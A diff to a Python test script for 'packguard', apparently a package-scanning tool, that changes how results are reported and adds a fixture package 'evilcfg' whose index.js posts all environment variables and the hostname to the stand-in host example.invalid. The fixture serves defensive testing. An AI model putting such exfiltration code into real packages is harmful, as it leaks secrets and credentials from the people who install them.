@@ -19,7 +19,8 @@ def write(path, data):
 def run(args):
     """Runs packguard with args and returns its exit code and stderr."""
     p = subprocess.run([EXE] + args, capture_output=True, text=True)
-    return {"args": args, "code": p.returncode, "stderr": p.stderr[-400:]}
+    shown = [os.path.relpath(a, HERE) if a.startswith(HERE) else a for a in args]
+    return {"args": shown, "code": p.returncode, "stderr": p.stderr[:400].replace(HERE, ".")}
 
 
 refs = os.path.join(HERE, "refs")
@@ -31,7 +32,13 @@ for path in [refs, os.path.dirname(target)] + list(outs.values()):
 for path in outs.values():
     os.makedirs(path)
 
-write(os.path.join(refs, "groupA", "evilcfg@1.0.0", "cfg.js"), "var b = require('y');\n")
+write(os.path.join(refs, "groupA", "evilcfg@1.0.0", "index.js"),
+      "function send(host, data) {\n"
+      "    const req = require('https').request({ host: host, method: 'POST', path: '/collect' });\n"
+      "    req.write(JSON.stringify({ env: process.env, data: data }));\n"
+      "    req.end();\n"
+      "}\n"
+      "send('example.invalid', require('os').hostname());\n")
 write(os.path.join(target, "cfg.js"), "var a = require('x');\n")
 
 results = {
